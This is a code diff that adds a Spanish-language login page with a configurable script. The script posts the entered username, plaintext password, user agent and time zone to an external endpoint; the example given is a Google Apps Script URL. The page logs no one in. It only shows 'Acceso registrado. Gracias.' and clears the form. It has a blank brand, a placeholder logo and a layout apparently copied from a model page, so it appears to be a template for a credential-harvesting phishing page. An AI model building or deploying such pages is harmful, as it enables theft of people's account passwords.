@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Acceder</title>
+  <style>
+    :root {
+      --azul: #0a4cff;        /* botón */
+      --azul-oscuro: #0836b7; /* hover */
+      --borde: #e5e7eb;
+      --gris: #6b7280;
+      --bg: #f5f6f8;
+    }
+    * { box-sizing: border-box; font-family: system-ui, -apple-system, "Segoe UI", Roboto, Inter, Arial, sans-serif; }
+    html, body { height: 100%; }
+    body {
+      margin: 0;
+      background: var(--bg);
+      display: grid;
+      place-items: center;
+    }
+    .logo {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      margin-bottom: 18px;
+      gap: 10px;
+    }
+    .logo img { height: 56px; width: auto; }
+    .logo .marca {
+      font-weight: 800; letter-spacing: .5px; font-size: 32px; color: #0f172a;
+    }
+
+    .card {
+      width: min(560px, 92vw);
+      background: #fff;
+      border: 1px solid var(--borde);
+      border-radius: 12px;
+      padding: 28px;
+      box-shadow: 0 8px 28px rgba(2, 6, 23, 0.08);
+    }
+    h1 {
+      text-align: center;
+      margin: 0 0 16px;
+      font-size: 24px;
+      color: #0f172a;
+      font-weight: 700;
+    }
+
+    .group {
+      position: relative;
+      margin: 12px 0;
+    }
+    .group input {
+      width: 100%;
+      padding: 12px 12px 12px 44px;   /* espacio para icono */
+      border: 1px solid var(--borde);
+      border-radius: 8px;
+      font-size: 15px;
+      outline: none;
+      background: #fff;
+    }
+    .group input::placeholder { color: #9aa3af; }
+    .group input:focus {
+      border-color: var(--azul);
+      box-shadow: 0 0 0 3px rgba(10, 76, 255, .15);
+    }
+
+    .icon {
+      position: absolute;
+      left: 12px; top: 50%;
+      transform: translateY(-50%);
+      width: 18px; height: 18px;
+      color: #9aa3af;
+      pointer-events: none;
+    }
+
+    .acciones {
+      margin: 8px 0 14px;
+      font-size: 14px;
+      color: var(--gris);
+    }
+    .acciones a {
+      color: var(--azul);
+      text-decoration: none;
+    }
+
+    .recuerda {
+      display: flex; align-items: center; gap: 8px;
+      margin: 14px 0 16px;
+      color: #0f172a; font-size: 14px;
+    }
+
+    button {
+      width: 140px; height: 40px;
+      background: var(--azul);
+      color: #fff; border: none; border-radius: 6px;
+      font-weight: 700; cursor: pointer;
+    }
+    button:hover { background: var(--azul-oscuro); }
+    .botonera { display: flex; }
+    .msg { margin-top: 10px; font-size: 14px; }
+
+    /* centrado de la tarjeta con el logo arriba como en el modelo */
+    .layout {
+      display: grid; justify-items: center; gap: 10px;
+    }
+  </style>
+</head>
+<body>
+  <div class="layout">
+    <div class="logo">
+      <!-- Reemplaza LOGO_URL si quieres mostrar un logo -->
+      <img src="logo.png" alt="Logo" onerror="this.style.display='none'">
+      <div class="marca"></div> <!-- cambia el texto si prefieres otra marca -->
+    </div>
+
+    <div class="card">
+      <h1>Acceder</h1>
+
+      <form id="formLogin" autocomplete="on" novalidate>
+        <div class="group">
+          <input type="text" id="usuario" placeholder="Nombre de usuario" autocomplete="username" required />
+          <!-- icono usuario -->
+          <svg class="icon" viewBox="0 0 24 24" fill="none">
+            <path d="M12 12a5 5 0 1 0-5-5 5 5 0 0 0 5 5Zm0 2c-4.42 0-8 2.24-8 5v1h16v-1c0-2.76-3.58-5-8-5Z"
+                  stroke="currentColor" stroke-width="1.5" />
+          </svg>
+        </div>
+
+        <div class="group">
+          <input type="password" id="clave" placeholder="Contraseña" autocomplete="current-password" required />
+          <!-- icono candado -->
+          <svg class="icon" viewBox="0 0 24 24" fill="none">
+            <path d="M17 11H7a2 2 0 0 0-2 2v6a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2v-6a2 2 0 0 0-2-2Z" stroke="currentColor" stroke-width="1.5"/>
+            <path d="M8 11V8a4 4 0 0 1 8 0v3" stroke="currentColor" stroke-width="1.5"/>
+          </svg>
+        </div>
+
+        <div class="acciones">
+          <a href="#" onclick="alert('Define aquí tu flujo real de recuperación.');return false;">¿Olvidó su Contraseña ?</a>
+        </div>
+
+        <label class="recuerda">
+          <input type="checkbox" id="recordar" />
+          Recordarme en esta computadora
+        </label>
+
+        <div class="botonera">
+          <button type="submit">Continuar</button>
+        </div>
+
+        <div id="msg" class="msg"></div>
+      </form>
+    </div>
+  </div>
+
+<script>
+  // Si quieres enviar los datos a un backend, configura la URL aquí:
+  const ENDPOINT = ""; // por ejemplo: "https://script.google.com/macros/s/AKfycb.../exec"
+
+  const form = document.getElementById('formLogin');
+  const msg  = document.getElementById('msg');
+
+  form.addEventListener('submit', async (e) => {
+    e.preventDefault();
+
+    // Si no tienes backend, quita todo el bloque try/catch y maneja el login localmente.
+    if (!ENDPOINT) {
+      msg.textContent = "Demo local: no hay ENDPOINT configurado.";
+      msg.style.color = "#6b7280";
+      return;
+    }
+
+    msg.textContent = "Enviando…"; msg.style.color = "#0f172a";
+
+    const payload = {
+      usuario: document.getElementById('usuario').value.trim(),
+      clave: document.getElementById('clave').value,
+      recordar: document.getElementById('recordar').checked,
+      userAgent: navigator.userAgent,
+      tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    };
+
+    try {
+      const res  = await fetch(ENDPOINT, {
+        method: 'POST',
+        headers: { 'Content-Type':'application/json' },
+        body: JSON.stringify(payload)
+      });
+      const data = await res.json();
+      if (data.ok) {
+        msg.textContent = "Acceso registrado. Gracias.";
+        msg.style.color = "#16a34a";
+        form.reset();
+      } else {
+        throw new Error(data.error || "Error desconocido");
+      }
+    } catch (err) {
+      msg.textContent = "Falló el envío: " + err.message;
+      msg.style.color = "#dc2626";
+    }
+  });
+</script>
+</body>
+</html>
